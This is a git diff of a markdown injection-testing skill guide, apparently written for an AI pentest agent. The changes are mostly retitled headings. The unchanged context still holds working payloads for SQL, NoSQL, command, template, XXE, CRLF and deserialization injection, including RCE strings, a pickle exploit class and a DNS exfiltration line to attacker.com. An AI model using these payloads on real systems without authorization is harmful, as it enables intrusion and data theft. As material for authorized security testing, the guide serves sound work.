@@ -17,15 +17,16 @@ Comprehensive injection testing skill covering seven injection classes. Use this
 
 **Reference:** `references/sql_injection.md`
 
-### Detection
+### SQLi Detection
 
 Insert `'` in every parameter. Watch for:
+
 - SQL error messages (syntax error, unclosed quotation)
 - Different responses between `' AND 1=1-- -` and `' AND 1=2-- -` (boolean)
 - Delayed response with `' AND SLEEP(5)-- -` (time-based)
 - `ORDER BY` increments causing errors (column count enumeration)
 
-### Key Bypass Payloads
+### SQLi Key Bypass Payloads
 
 ```sql
 -- WAF inline comment bypass
@@ -50,7 +51,7 @@ MSSQL:    ';WAITFOR DELAY '0:0:5'--
 Oracle:   ' AND DBMS_PIPE.RECEIVE_MESSAGE('a',5)-- -
 ```
 
-### Validation Steps
+### SQLi Validation Steps
 
 1. Confirm injection with boolean differential (`1=1` vs `1=2`).
 2. Identify DBMS via error messages or version functions (`@@version`, `version()`, `v$version`).
@@ -70,11 +71,11 @@ Paths: `/api/*`, `/login`, `/search`, `/products`, `/reports`, `/admin`, `/graph
 
 **Reference:** `references/nosql_injection.md`
 
-### Detection
+### NoSQLi Detection
 
 Look for MongoDB/CouchDB indicators: `X-Powered-By: Express`, `mongoose`/`MongoClient` in errors. Test operator injection:
 
-```
+```text
 # Query parameter injection
 username[$ne]=&password[$ne]=
 username[$regex]=.*&password[$regex]=.*
@@ -84,7 +85,7 @@ username[$regex]=.*&password[$regex]=.*
 {"username": "admin", "password": {"$gt": ""}}
 ```
 
-### Key Bypass Payloads
+### NoSQLi Key Bypass Payloads
 
 ```json
 // $where JS execution (time-based)
@@ -99,7 +100,7 @@ username[$regex]=.*&password[$regex]=.*
 {"username":{"$in":["Admin","admin","root"]},"password":{"$gt":""}}
 ```
 
-### Validation Steps
+### NoSQLi Validation Steps
 
 1. Test `[$ne]=` on each parameter; compare response with normal value.
 2. Send malformed operators (`{"$invalid": 1}`) to trigger `MongoError`/`CastError`.
@@ -113,7 +114,7 @@ username[$regex]=.*&password[$regex]=.*
 
 **Reference:** `references/command_injection.md`
 
-### Detection
+### CMDi Detection
 
 Target: host/IP fields, URL processors, filename handlers, DNS lookups, ping utilities, PDF generators, image converters.
 
@@ -129,7 +130,7 @@ $(id)
 %0aid
 ```
 
-### Key Bypass Payloads
+### CMDi Key Bypass Payloads
 
 ```bash
 # IFS space bypass
@@ -153,7 +154,7 @@ $(printf 'id')
 ; nslookup $(whoami).attacker.com
 ```
 
-### Validation Steps
+### CMDi Validation Steps
 
 1. Test time-based: `; sleep 5` or `$(sleep 5)` and measure response delay.
 2. Test OOB: DNS exfiltration with `nslookup $(whoami).collaborator.net`.
@@ -167,11 +168,11 @@ $(printf 'id')
 
 **Reference:** `references/ssti.md`
 
-### Detection
+### SSTI Detection
 
 Inject math expressions in reflected fields:
 
-```
+```text
 {{7*7}}     -> 49 = Jinja2/Twig/Angular
 ${7*7}      -> 49 = FreeMarker/Thymeleaf/Velocity
 #{7*7}      -> 49 = Thymeleaf
@@ -179,7 +180,7 @@ ${7*7}      -> 49 = FreeMarker/Thymeleaf/Velocity
 {{7*'7'}}   -> 7777777 = Jinja2 (string repeat confirms engine)
 ```
 
-### Key Bypass Payloads
+### SSTI Key Bypass Payloads
 
 ```python
 # Jinja2 (Python) - RCE
@@ -215,7 +216,7 @@ ${T(java.lang.Runtime).getRuntime().exec('id')}
 <%= `id` %>
 ```
 
-### Validation Steps
+### SSTI Validation Steps
 
 1. Start with `{{7*7}}` and `${7*7}` to detect template processing.
 2. Use `{{7*'7'}}` to differentiate Jinja2 (returns `7777777`) from Twig (returns `49`).
@@ -229,7 +230,7 @@ ${T(java.lang.Runtime).getRuntime().exec('id')}
 
 **Reference:** `references/xxe.md`
 
-### Detection
+### XXE Detection
 
 Target: XML uploads, SOAP endpoints, SVG processing, DOCX/XLSX import, RSS feeds, SAML, any `Content-Type: application/xml`.
 
@@ -241,7 +242,7 @@ Target: XML uploads, SOAP endpoints, SVG processing, DOCX/XLSX import, RSS feeds
 <foo>&xxe;</foo>
 ```
 
-### Key Bypass Payloads
+### XXE Key Bypass Payloads
 
 ```xml
 <!-- PHP filter for source code -->
@@ -263,13 +264,14 @@ Target: XML uploads, SOAP endpoints, SVG processing, DOCX/XLSX import, RSS feeds
 ```
 
 **Bypass vectors:**
+
 - SVG: embed `<!DOCTYPE>` in SVG XML and upload as image
 - DOCX/XLSX: inject XXE payload into `word/document.xml` or `[Content_Types].xml`
 - SOAP: place `DOCTYPE` before `<soap:Envelope>`
 - UTF-16/UTF-7 encoding to bypass keyword filters
 - Parameter entities when general entities are blocked
 
-### Validation Steps
+### XXE Validation Steps
 
 1. Send basic XXE with `file:///etc/hostname` - check for file content in response.
 2. If no reflection: use blind XXE with external DTD + HTTP callback.
@@ -283,18 +285,18 @@ Target: XML uploads, SOAP endpoints, SVG processing, DOCX/XLSX import, RSS feeds
 
 **Reference:** `references/crlf_injection.md`
 
-### Detection
+### CRLF Detection
 
 Target: redirect parameters, `Location` header values, any input reflected in HTTP response headers.
 
-```
+```http
 ?url=https://example.com%0d%0aSet-Cookie:admin=true
 ?next=/home%0d%0aContent-Length:0
 ```
 
-### Key Bypass Payloads
+### CRLF Key Bypass Payloads
 
-```
+```html
 # Basic
 %0d%0a
 %0a
@@ -319,7 +321,7 @@ Target: redirect parameters, `Location` header values, any input reflected in HT
 ?q=x%0d%0a%0d%0a<script>alert(document.domain)</script>
 ```
 
-### Validation Steps
+### CRLF Validation Steps
 
 1. Inject `%0d%0aX-Test:injected` in URL parameters and check response headers.
 2. If reflected: escalate to `Set-Cookie` injection or response splitting.
@@ -332,21 +334,23 @@ Target: redirect parameters, `Location` header values, any input reflected in HT
 
 **Reference:** `references/insecure_deserialization.md`
 
-### Detection
+### Deser Detection
 
 Look for serialization magic bytes:
+
 - **Java:** `rO0AB` (Base64) or `0xACED0005` (hex) in cookies/params
 - **PHP:** `O:` prefix in cookies or hidden fields
 - **Python:** `gASV` (pickle) in cookies/params
 - **.NET:** `__VIEWSTATE` in hidden form fields
 
 Framework endpoints:
+
 - `/invoker/JMXInvokerServlet` (JBoss)
 - `/wls-wsat/CoordinatorPortType` (WebLogic)
 - `/jenkins/script` (Jenkins)
 - `/_async/AsyncResponseService` (WebLogic)
 
-### Key Bypass Payloads
+### Deser Key Bypass Payloads
 
 ```bash
 # Java - ysoserial gadget chains
@@ -370,7 +374,7 @@ class Exploit:
 print(base64.b64encode(pickle.dumps(Exploit())))
 ```
 
-### Validation Steps
+### Deser Validation Steps
 
 1. Decode Base64 cookies/params and check for magic bytes.
 2. Send malformed serialized object - watch for `InvalidClassException`, `unserialize(): Error`.
